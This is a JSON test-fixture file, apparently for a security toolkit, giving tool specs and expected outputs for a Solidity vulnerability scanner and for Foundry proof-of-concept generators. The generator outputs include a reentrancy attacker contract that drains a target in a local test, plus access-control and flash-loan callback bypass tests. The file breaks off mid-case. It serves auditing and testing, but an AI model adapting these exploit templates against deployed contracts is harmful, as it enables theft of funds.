@@ -1,0 +1,878 @@
+{
+ "python": [
+  "decepticon.tools.contracts.tools:CONTRACT_TOOLS"
+ ],
+ "specs": {
+  "solidity_scan": {
+   "description": "Run offline Solidity pattern scanner.\n\nReturns findings for: reentrancy, tx.origin, delegatecall, bad randomness,\nunchecked ecrecover, proxy init, missing access control, unchecked casts,\nflash-loan callbacks, oracle abuse.\n\nArgs:\n    source: Raw Solidity source code to scan.",
+   "properties": {
+    "source": {
+     "type": "string"
+    }
+   },
+   "required": [
+    "source"
+   ]
+  },
+  "solidity_scan_file": {
+   "description": "Read a .sol file from disk and run the pattern scanner.",
+   "properties": {
+    "path": {
+     "type": "string"
+    }
+   },
+   "required": [
+    "path"
+   ]
+  },
+  "slither_ingest": {
+   "description": "Ingest a Slither ``--json -`` output file into the engagement KG.\n\nWrites flow directly through ``KGStore.record_observations`` — a\nsingle atomic batch per file. Workflow: run ``slither . --json\nout.json`` then call this tool with the path to ``out.json``.",
+   "properties": {
+    "path": {
+     "type": "string"
+    }
+   },
+   "required": [
+    "path"
+   ]
+  },
+  "foundry_reentrancy_test": {
+   "description": "Generate a Foundry reentrancy PoC test for target.function.",
+   "properties": {
+    "target": {
+     "type": "string"
+    },
+    "function": {
+     "type": "string"
+    },
+    "target_path": {
+     "type": "string",
+     "default": "src/Target.sol"
+    }
+   },
+   "required": [
+    "target",
+    "function"
+   ]
+  },
+  "foundry_access_test": {
+   "description": "Generate a Foundry access-control bypass test for target.function.",
+   "properties": {
+    "target": {
+     "type": "string"
+    },
+    "function": {
+     "type": "string"
+    },
+    "target_path": {
+     "type": "string",
+     "default": "src/Target.sol"
+    }
+   },
+   "required": [
+    "target",
+    "function"
+   ]
+  },
+  "foundry_flashloan_test": {
+   "description": "Generate a Foundry flash-loan callback auth test for target.",
+   "properties": {
+    "target": {
+     "type": "string"
+    },
+    "target_path": {
+     "type": "string",
+     "default": "src/Target.sol"
+    }
+   },
+   "required": [
+    "target"
+   ]
+  }
+ },
+ "cases": [
+  {
+   "tool": "solidity_scan",
+   "name": "empty",
+   "args": {
+    "source": ""
+   },
+   "files": {},
+   "expected": {
+    "output": [],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "clean",
+   "args": {
+    "source": "pragma solidity ^0.8.20;\ncontract C {}\n"
+   },
+   "files": {},
+   "expected": {
+    "output": [],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "reentrancy",
+   "args": {
+    "source": "function withdraw() external { (bool ok,) = msg.sender.CALL{gas: 1, Value : 1}(\"\"); }"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0002",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "function withdraw() external { (bool ok,) = msg.sender.CALL{gas: 1, Value : 1}(\"\"); }",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     },
+     {
+      "id": "sol-0001",
+      "rule": "reentrancy.external-call-before-write",
+      "severity": "high",
+      "line": 1,
+      "snippet": "function withdraw() external { (bool ok,) = msg.sender.CALL{gas: 1, Value : 1}(\"\"); }",
+      "description": "Low-level .call{value:...} is used. Ensure state updates happen BEFORE the external call (checks-effects-interactions) and add ReentrancyGuard.",
+      "cwe": "CWE-841",
+      "recommendation": "Move state updates above the external call; add nonReentrant modifier."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "call without value",
+   "args": {
+    "source": "a.call{gas: 1}(\"\"); a.call(x)\n;"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "call.return-ignored",
+      "severity": "low",
+      "line": 1,
+      "snippet": "a.call{gas: 1}(\"\"); a.call(x)",
+      "description": "Low-level call result not explicitly required to be true. Failing external calls may be silently ignored.",
+      "cwe": "CWE-252",
+      "recommendation": "require(success) after every .call()."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "call.return-ignored",
+      "severity": "low",
+      "line": 1,
+      "snippet": "a.call{gas: 1}(\"\"); a.call(x)",
+      "description": "Low-level call result not explicitly required to be true. Failing external calls may be silently ignored.",
+      "cwe": "CWE-252",
+      "recommendation": "require(success) after every .call()."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "tx origin",
+   "args": {
+    "source": "require(tx.origin == o); my_tx.origin; tx.originX"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "auth.tx-origin",
+      "severity": "high",
+      "line": 1,
+      "snippet": "require(tx.origin == o); my_tx.origin; tx.originX",
+      "description": "tx.origin used for authorization. Phishing contracts can impersonate users via relayed calls.",
+      "cwe": "CWE-290",
+      "recommendation": "Use msg.sender with access-controlled roles."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "delegatecall",
+   "args": {
+    "source": "t.delegateCall (d);\ndelegatecall"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "delegatecall.unchecked-target",
+      "severity": "critical",
+      "line": 1,
+      "snippet": "t.delegateCall (d);",
+      "description": "delegatecall to a non-constant address lets the callee read/write this contract's storage — often catastrophic (parity multisig class).",
+      "cwe": "CWE-829",
+      "recommendation": "Only delegatecall to an immutable, audited implementation."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "time",
+   "args": {
+    "source": "block.timestamp; now; nowhere; _now"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "block.timestamp; now; nowhere; _now",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "block.timestamp; now; nowhere; _now",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "ecrecover",
+   "args": {
+    "source": "ecrecover(h);ecrecover\n(h)"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "signature.ecrecover-unchecked",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "ecrecover(h);ecrecover",
+      "description": "ecrecover can return address(0) on malformed input. Unchecked callers accept zero-address signatures as valid.",
+      "cwe": "CWE-347",
+      "recommendation": "require(recovered != address(0), \"bad sig\") immediately after ecrecover."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "signature.ecrecover-unchecked",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "ecrecover(h);ecrecover",
+      "description": "ecrecover can return address(0) on malformed input. Unchecked callers accept zero-address signatures as valid.",
+      "cwe": "CWE-347",
+      "recommendation": "require(recovered != address(0), \"bad sig\") immediately after ecrecover."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "initialize",
+   "args": {
+    "source": "function initialize(\n address a) public {}\nfunction initialize() internal {}"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0002",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "function initialize(",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     },
+     {
+      "id": "sol-0001",
+      "rule": "proxy.uninitialized-impl",
+      "severity": "high",
+      "line": 1,
+      "snippet": "function initialize(",
+      "description": "initialize() is public/external. Upgradeable proxies must invoke initialize() in the same transaction as deployment OR guard it with the Initializable modifier.",
+      "cwe": "CWE-665",
+      "recommendation": "Add `initializer` modifier from OZ Initializable and call _disableInitializers() in the implementation constructor."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "access",
+   "args": {
+    "source": "function a() public {}\nfunction b(uint x) external onlyOwner {}\nfunction c() public nonReentrant {}\nfunction d() external onlyKeeper {}\nfunction e() private {}\nfunction f() public\n onlyOwner {}"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "function a() public {}",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 6,
+      "snippet": "function f() public",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "casts",
+   "args": {
+    "source": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     },
+     {
+      "id": "sol-0003",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     },
+     {
+      "id": "sol-0004",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     },
+     {
+      "id": "sol-0005",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "uint8(a) uint16( b ) uint32(c.d) uint64(e) uint128(f) uint256(g) uint8(1)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "flash loan",
+   "args": {
+    "source": "function onFlashLoan(address a) external {}\nfunction executeOperation() public {}\nfunction flashLoanCallback() internal {}"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "function onFlashLoan(address a) external {}",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     },
+     {
+      "id": "sol-0003",
+      "rule": "flashloan.callback-no-auth",
+      "severity": "high",
+      "line": 1,
+      "snippet": "function onFlashLoan(address a) external {}",
+      "description": "Flash loan callback without an initiator check. Attackers can directly call it to impersonate an in-progress flash loan.",
+      "cwe": "CWE-306",
+      "recommendation": "require(msg.sender == address(LENDING_POOL)) and require(initiator == address(this))."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "access.missing-modifier",
+      "severity": "medium",
+      "line": 2,
+      "snippet": "function executeOperation() public {}",
+      "description": "Public/external function without an access modifier. Confirm it is intentionally callable by anyone.",
+      "cwe": "CWE-284",
+      "recommendation": "Add an access modifier, or comment why it is intentionally permissionless."
+     },
+     {
+      "id": "sol-0004",
+      "rule": "flashloan.callback-no-auth",
+      "severity": "high",
+      "line": 2,
+      "snippet": "function executeOperation() public {}",
+      "description": "Flash loan callback without an initiator check. Attackers can directly call it to impersonate an in-progress flash loan.",
+      "cwe": "CWE-306",
+      "recommendation": "require(msg.sender == address(LENDING_POOL)) and require(initiator == address(this))."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "oracle",
+   "args": {
+    "source": "getPrice() latestAnswer () slot0( getReserves() price()"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "oracle.single-source-price",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "getPrice() latestAnswer () slot0( getReserves() price()",
+      "description": "Reads from a single on-chain price source without TWAP or secondary oracle. Manipulable via large swaps / flash loans.",
+      "cwe": "CWE-345",
+      "recommendation": "Use Chainlink with heartbeat check + a TWAP fallback."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "oracle.single-source-price",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "getPrice() latestAnswer () slot0( getReserves() price()",
+      "description": "Reads from a single on-chain price source without TWAP or secondary oracle. Manipulable via large swaps / flash loans.",
+      "cwe": "CWE-345",
+      "recommendation": "Use Chainlink with heartbeat check + a TWAP fallback."
+     },
+     {
+      "id": "sol-0003",
+      "rule": "oracle.single-source-price",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "getPrice() latestAnswer () slot0( getReserves() price()",
+      "description": "Reads from a single on-chain price source without TWAP or secondary oracle. Manipulable via large swaps / flash loans.",
+      "cwe": "CWE-345",
+      "recommendation": "Use Chainlink with heartbeat check + a TWAP fallback."
+     },
+     {
+      "id": "sol-0004",
+      "rule": "oracle.single-source-price",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "getPrice() latestAnswer () slot0( getReserves() price()",
+      "description": "Reads from a single on-chain price source without TWAP or secondary oracle. Manipulable via large swaps / flash loans.",
+      "cwe": "CWE-345",
+      "recommendation": "Use Chainlink with heartbeat check + a TWAP fallback."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "call result",
+   "args": {
+    "source": "bool success, bytes memory d = t.call(x);\n(bool ok,) = t.call(x);"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "call.return-ignored",
+      "severity": "low",
+      "line": 1,
+      "snippet": "bool success, bytes memory d = t.call(x);",
+      "description": "Low-level call result not explicitly required to be true. Failing external calls may be silently ignored.",
+      "cwe": "CWE-252",
+      "recommendation": "require(success) after every .call()."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "call.return-ignored",
+      "severity": "low",
+      "line": 2,
+      "snippet": "(bool ok,) = t.call(x);",
+      "description": "Low-level call result not explicitly required to be true. Failing external calls may be silently ignored.",
+      "cwe": "CWE-252",
+      "recommendation": "require(success) after every .call()."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "same line sorts by rule",
+   "args": {
+    "source": "now ecrecover(tx.origin) uint8(x)"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "auth.tx-origin",
+      "severity": "high",
+      "line": 1,
+      "snippet": "now ecrecover(tx.origin) uint8(x)",
+      "description": "tx.origin used for authorization. Phishing contracts can impersonate users via relayed calls.",
+      "cwe": "CWE-290",
+      "recommendation": "Use msg.sender with access-controlled roles."
+     },
+     {
+      "id": "sol-0004",
+      "rule": "math.unchecked-cast",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "now ecrecover(tx.origin) uint8(x)",
+      "description": "Narrowing uint → smaller uint without SafeCast. Values above the target range wrap silently and can bypass checks.",
+      "cwe": "CWE-197",
+      "recommendation": "Use OZ SafeCast.toUintNN or explicit range check."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "now ecrecover(tx.origin) uint8(x)",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     },
+     {
+      "id": "sol-0003",
+      "rule": "signature.ecrecover-unchecked",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "now ecrecover(tx.origin) uint8(x)",
+      "description": "ecrecover can return address(0) on malformed input. Unchecked callers accept zero-address signatures as valid.",
+      "cwe": "CWE-347",
+      "recommendation": "require(recovered != address(0), \"bad sig\") immediately after ecrecover."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "unicode words",
+   "args": {
+    "source": "énow noẃ ünow; tx.origin "
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "auth.tx-origin",
+      "severity": "high",
+      "line": 1,
+      "snippet": "énow noẃ ünow; tx.origin",
+      "description": "tx.origin used for authorization. Phishing contracts can impersonate users via relayed calls.",
+      "cwe": "CWE-290",
+      "recommendation": "Use msg.sender with access-controlled roles."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "énow noẃ ünow; tx.origin",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "separators that are not newlines",
+   "args": {
+    "source": "a\fb\rnow\n now\n"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "a",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     },
+     {
+      "id": "sol-0002",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 2,
+      "snippet": "b",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan",
+   "name": "long line",
+   "args": {
+    "source": "     now xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx"
+   },
+   "files": {},
+   "expected": {
+    "output": [
+     {
+      "id": "sol-0001",
+      "rule": "randomness.block-timestamp",
+      "severity": "medium",
+      "line": 1,
+      "snippet": "now xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx",
+      "description": "block.timestamp / now used as entropy. Miners can influence timestamps within a ~15s window.",
+      "cwe": "CWE-338",
+      "recommendation": "Use Chainlink VRF or commit-reveal for randomness."
+     }
+    ],
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan_file",
+   "name": "missing",
+   "args": {
+    "path": "/nonexistent/decepticon/a.sol"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "error": "[Errno 2] No such file or directory: '/nonexistent/decepticon/a.sol'"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "solidity_scan_file",
+   "name": "directory",
+   "args": {
+    "path": "/"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "error": "[Errno 21] Is a directory: '/'"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "slither_ingest",
+   "name": "missing",
+   "args": {
+    "path": "/nonexistent/decepticon/out.json"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "error": "[Errno 2] No such file or directory: '/nonexistent/decepticon/out.json'"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_reentrancy_test",
+   "name": "default path",
+   "args": {
+    "target": "Vault",
+    "function": "withdraw"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/Vault_Reentrancy.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — reentrancy on Vault.withdraw\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/Target.sol\";\n\ncontract ReentrancyAttacker {\n    Vault public target;\n    uint256 public count;\n\n    constructor(address _t) payable {\n        target = Vault(_t);\n    }\n\n    function attack() external payable {\n        target.withdraw{value: msg.value}();\n    }\n\n    receive() external payable {\n        if (count < 3) {\n            count++;\n            // Re-enter while target's state is not yet updated\n            target.withdraw();\n        }\n    }\n}\n\ncontract Test_withdraw is Test {\n    Vault target;\n    ReentrancyAttacker attacker;\n\n    function setUp() public {\n        target = new Vault();\n        attacker = new ReentrancyAttacker(address(target));\n        vm.deal(address(attacker), 10 ether);\n    }\n\n    function test_reentrancy_drains_target() public {\n        // Prime target with 50 ether\n        vm.deal(address(target), 50 ether);\n        uint256 beforeAttack = address(target).balance;\n\n        attacker.attack{value: 1 ether}();\n\n        // If the bug is real, target is drained to well below its initial balance\n        assertLt(address(target).balance, beforeAttack - 3 ether, \"no reentrancy drain\");\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_reentrancy_test",
+   "name": "path",
+   "args": {
+    "target": "V",
+    "function": "f",
+    "target_path": "src/x/V.sol"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/V_Reentrancy.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — reentrancy on V.f\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/x/V.sol\";\n\ncontract ReentrancyAttacker {\n    V public target;\n    uint256 public count;\n\n    constructor(address _t) payable {\n        target = V(_t);\n    }\n\n    function attack() external payable {\n        target.f{value: msg.value}();\n    }\n\n    receive() external payable {\n        if (count < 3) {\n            count++;\n            // Re-enter while target's state is not yet updated\n            target.f();\n        }\n    }\n}\n\ncontract Test_f is Test {\n    V target;\n    ReentrancyAttacker attacker;\n\n    function setUp() public {\n        target = new V();\n        attacker = new ReentrancyAttacker(address(target));\n        vm.deal(address(attacker), 10 ether);\n    }\n\n    function test_reentrancy_drains_target() public {\n        // Prime target with 50 ether\n        vm.deal(address(target), 50 ether);\n        uint256 beforeAttack = address(target).balance;\n\n        attacker.attack{value: 1 ether}();\n\n        // If the bug is real, target is drained to well below its initial balance\n        assertLt(address(target).balance, beforeAttack - 3 ether, \"no reentrancy drain\");\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_reentrancy_test",
+   "name": "empty",
+   "args": {
+    "target": "",
+    "function": ""
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/_Reentrancy.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — reentrancy on .\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/Target.sol\";\n\ncontract ReentrancyAttacker {\n     public target;\n    uint256 public count;\n\n    constructor(address _t) payable {\n        target = (_t);\n    }\n\n    function attack() external payable {\n        target.{value: msg.value}();\n    }\n\n    receive() external payable {\n        if (count < 3) {\n            count++;\n            // Re-enter while target's state is not yet updated\n            target.();\n        }\n    }\n}\n\ncontract Test_ is Test {\n     target;\n    ReentrancyAttacker attacker;\n\n    function setUp() public {\n        target = new ();\n        attacker = new ReentrancyAttacker(address(target));\n        vm.deal(address(attacker), 10 ether);\n    }\n\n    function test_reentrancy_drains_target() public {\n        // Prime target with 50 ether\n        vm.deal(address(target), 50 ether);\n        uint256 beforeAttack = address(target).balance;\n\n        attacker.attack{value: 1 ether}();\n\n        // If the bug is real, target is drained to well below its initial balance\n        assertLt(address(target).balance, beforeAttack - 3 ether, \"no reentrancy drain\");\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_access_test",
+   "name": "default path",
+   "args": {
+    "target": "Vault",
+    "function": "withdraw"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/Vault_Access.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — unauthorised call of Vault.withdraw\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/Target.sol\";\n\ncontract Test_AccessControl is Test {\n    Vault target;\n    address constant ATTACKER = address(0xBADC0DE);\n\n    function setUp() public {\n        target = new Vault();\n    }\n\n    function test_unauthorised_call_reverts() public {\n        vm.startPrank(ATTACKER);\n        // EXPECTATION: call should revert with access-control error.\n        // Fail if the unauthorised call succeeds.\n        vm.expectRevert();\n        target.withdraw();\n        vm.stopPrank();\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_access_test",
+   "name": "path",
+   "args": {
+    "target": "V",
+    "function": "f",
+    "target_path": "src/x/V.sol"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/V_Access.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — unauthorised call of V.f\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/x/V.sol\";\n\ncontract Test_AccessControl is Test {\n    V target;\n    address constant ATTACKER = address(0xBADC0DE);\n\n    function setUp() public {\n        target = new V();\n    }\n\n    function test_unauthorised_call_reverts() public {\n        vm.startPrank(ATTACKER);\n        // EXPECTATION: call should revert with access-control error.\n        // Fail if the unauthorised call succeeds.\n        vm.expectRevert();\n        target.f();\n        vm.stopPrank();\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_access_test",
+   "name": "empty",
+   "args": {
+    "target": "",
+    "function": ""
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/_Access.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — unauthorised call of .\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/Target.sol\";\n\ncontract Test_AccessControl is Test {\n     target;\n    address constant ATTACKER = address(0xBADC0DE);\n\n    function setUp() public {\n        target = new ();\n    }\n\n    function test_unauthorised_call_reverts() public {\n        vm.startPrank(ATTACKER);\n        // EXPECTATION: call should revert with access-control error.\n        // Fail if the unauthorised call succeeds.\n        vm.expectRevert();\n        target.();\n        vm.stopPrank();\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_flashloan_test",
+   "name": "default path",
+   "args": {
+    "target": "Vault"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/Vault_FlashLoan.t.sol",
+     "source": "// SPDX-License-Identifier: UNLICENSED\n// Foundry PoC — flash loan callback auth on Vault\npragma solidity ^0.8.20;\n\nimport \"forge-std/Test.sol\";\nimport \"src/Target.sol\";\n\ncontract Test_FlashLoanCallback is Test {\n    Vault target;\n    address constant FAKE_POOL = address(0xCAFE);\n\n    function setUp() public {\n        target = new Vault();\n    }\n\n    function test_callback_requires_pool_initiator() public {\n        address[] memory assets = new address[](1);\n        uint256[] memory amounts = new uint256[](1);\n        uint256[] memory premiums = new uint256[](1);\n\n        // Call the callback directly from a non-pool account with\n        // initiator = attacker. Vulnerable contracts accept and execute.\n        vm.prank(FAKE_POOL);\n        bool ok = target.executeOperation(assets, amounts, premiums, msg.sender, bytes(\"\"));\n        assertTrue(ok, \"callback accepted from non-pool context\");\n    }\n}\n"
+    },
+    "files_after": {}
+   }
+  },
+  {
+   "tool": "foundry_flashloan_test",
+   "name": "path",
+   "args": {
+    "target": "{x}",
+    "target_path": "é.sol"
+   },
+   "files": {},
+   "expected": {
+    "output": {
+     "path": "test/{x}_FlashLoan.t.sol",
